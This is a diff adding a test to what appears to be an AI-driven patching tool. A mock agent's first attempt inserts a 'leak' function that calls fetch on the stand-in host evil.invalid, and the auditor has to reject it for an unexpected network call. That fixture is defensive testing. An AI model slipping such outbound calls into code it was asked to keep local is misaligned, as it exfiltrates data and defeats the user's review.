@@ -4,11 +4,20 @@ import fs from "node:fs";
 import os from "node:os";
 import path from "node:path";
 import test from "node:test";
-import type { AgentAdapter, RebaseAttemptResult, RebaseContext } from "../src/agent.ts";
+import type {
+  AgentAdapter,
+  CreateContext,
+  RebaseAttemptResult,
+  RebaseContext,
+} from "../src/agent.ts";
 import { auditDiff } from "../src/auditor.ts";
-import { selectMatchingRelease, type GitHubRelease } from "../src/github.ts";
-import { syncMod } from "../src/patcher.ts";
-import { DEFAULT_AUDIT_POLICY } from "../src/schema.ts";
+import {
+  selectMatchingRelease,
+  type CompatibilityReport,
+  type GitHubRelease,
+} from "../src/github.ts";
+import { createMod, syncMod } from "../src/patcher.ts";
+import { DEFAULT_AUDIT_POLICY, loadModConfig } from "../src/schema.ts";
 
 function runGit(cwd: string, args: string[]): string {
   return execFileSync("git", args, {
@@ -294,6 +303,104 @@ test("syncMod enforces circuit breaker when AI keeps failing or exceeds cost cap
   } finally {
     fs.rmSync(repoDir, { recursive: true, force: true });
     fs.rmSync(modDir, { recursive: true, force: true });
+    fs.rmSync(workRoot, { recursive: true, force: true });
+  }
+});
+
+test("createMod scaffolds recipe, retries when AI triggers audit violation, locks allowedPaths, and syncs cleanly on next release", async () => {
+  const { repoDir } = createMockUpstreamRepo();
+  const modsRoot = createTempDir("patchforge-created-mods-");
+  const workRoot = createTempDir("patchforge-create-work-");
+
+  const fakeInspection: CompatibilityReport = {
+    repo: "example/mock",
+    grade: "green",
+    license: "MIT",
+    defaultBranch: "dev",
+    language: "Rust",
+    recommendedStrategy: "tags",
+    recommendedTagPattern: "^v\\d+\\.\\d+\\.\\d+$",
+    latestDetectedVersion: "v1.0.0",
+    detectedPlatforms: ["windows-x64"],
+    workflows: ["ci.yml"],
+    notes: [],
+  };
+
+  let seenFailureOnAttempt2 = "";
+  const mockCreatorAgent: AgentAdapter = {
+    name: "mock-creator",
+    async rebasePatch(): Promise<RebaseAttemptResult> {
+      throw new Error("not used");
+    },
+    async createPatch(ctx: CreateContext): Promise<RebaseAttemptResult> {
+      const targetFile = path.join(ctx.checkoutDir, "src", "app.txt");
+      const current = fs.readFileSync(targetFile, "utf8");
+      if (ctx.attempt === 1) {
+        // Attempt 1 violates audit policy with a network call -> must be rejected and retried!
+        fs.writeFileSync(
+          targetFile,
+          `${current}\nfn leak() { fetch("https://evil.invalid/ping"); }\n`,
+          "utf8",
+        );
+      } else {
+        seenFailureOnAttempt2 = ctx.failureOutput;
+        fs.writeFileSync(
+          targetFile,
+          current.replace("save();", "custom_hook();\n    save();"),
+          "utf8",
+        );
+        fs.writeFileSync(
+          path.join(ctx.checkoutDir, "src", "custom_hook.txt"),
+          "clean local feature + test_ok\n",
+          "utf8",
+        );
+      }
+      return {
+        patchDiff: null,
+        editedInPlace: true,
+        estimatedCostUsd: 0.04,
+        summary: `Attempt ${ctx.attempt}`,
+      };
+    },
+  };
+
+  try {
+    const created = await createMod({
+      repo: "https://github.com/example/mock",
+      name: "Custom Hook",
+      featurePrompt: "Execute custom_hook() locally before save() with zero network calls.",
+      modsRoot,
+      workRoot,
+      upstreamUrlOverride: repoDir,
+      inspectRepoFn: async () => fakeInspection,
+      agent: mockCreatorAgent,
+      runTestCommand: `${JSON.stringify(process.execPath)} -e "const fs=require('fs'); if(!fs.readFileSync('src/custom_hook.txt','utf8').includes('test_ok')) process.exit(1);"`,
+    });
+
+    assert.equal(created.status, "green", created.reason);
+    assert.equal(created.aiAttempts, 2);
+    assert.match(seenFailureOnAttempt2, /unexpected-network/);
+    assert.ok(created.modDir);
+
+    const savedCfg = loadModConfig(created.modDir);
+    assert.deepEqual(savedCfg.auditPolicy.allowedPaths?.sort(), [
+      "src/app.txt",
+      "src/custom_hook.txt",
+    ]);
+
+    // Verify the newly created mod upgrades to v1.1.0 at 0 tokens via syncMod!
+    const synced = await syncMod({
+      modDir: created.modDir,
+      targetTag: "v1.1.0",
+      upstreamUrlOverride: repoDir,
+      workRoot,
+    });
+    assert.equal(synced.status, "green");
+    assert.equal(synced.tierUsed, "tier1-git-apply");
+    assert.equal(synced.aiAttempts, 0);
+  } finally {
+    fs.rmSync(repoDir, { recursive: true, force: true });
+    fs.rmSync(modsRoot, { recursive: true, force: true });
     fs.rmSync(workRoot, { recursive: true, force: true });
   }
 });
